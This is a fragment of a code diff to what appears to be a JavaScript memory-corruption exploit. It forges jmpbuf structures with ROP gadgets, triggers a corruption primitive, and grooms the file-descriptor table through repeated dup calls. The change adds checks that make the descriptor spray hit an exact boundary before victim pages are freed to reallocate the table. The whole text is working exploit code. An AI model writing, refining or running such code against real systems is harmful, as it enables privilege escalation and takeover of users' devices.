@@ -2665,10 +2665,19 @@ return;
     forgeJmpbufAt(JMPBUF_ROP, targets.pop_rax, stage.backing + P12FD_CHAIN);
     triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
     const p12fdG2L = stage_view.getUint32(RESULT_OFF, true), p12fdG2H = stage_view.getUint32(RESULT_OFF + 4, true);
-    p12fdBuildDup(138, p12_shm_fd);
+    if (p12fdG2H !== 0 || p12fdG2L >= 0x7ff) {
+      verdict(`P12FD_FD_BOUNDARY_FAIL|after-g2=0x${hex32(p12fdG2H)}${hex32(p12fdG2L)}`, 'fail');
+      return;
+    }
+    const p12fdG3Count = 0x7ff - p12fdG2L;
+    p12fdBuildDup(p12fdG3Count, p12_shm_fd);
     forgeJmpbufAt(JMPBUF_ROP, targets.pop_rax, stage.backing + P12FD_CHAIN);
     triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
     const p12fdG3L = stage_view.getUint32(RESULT_OFF, true), p12fdG3H = stage_view.getUint32(RESULT_OFF + 4, true);
+    if (p12fdG3H !== 0 || p12fdG3L !== 0x7ff) {
+      verdict(`P12FD_FD_BOUNDARY_FAIL|after-g3=0x${hex32(p12fdG3H)}${hex32(p12fdG3L)}`, 'fail');
+      return;
+    }
     // Free all 48 victim pages, then one dup allocates the active 4096-entry table immediately.
     p12fdPos = P12FD_CHAIN;
     p12fdPush(targets.pop_rax); p12fdPush(480);
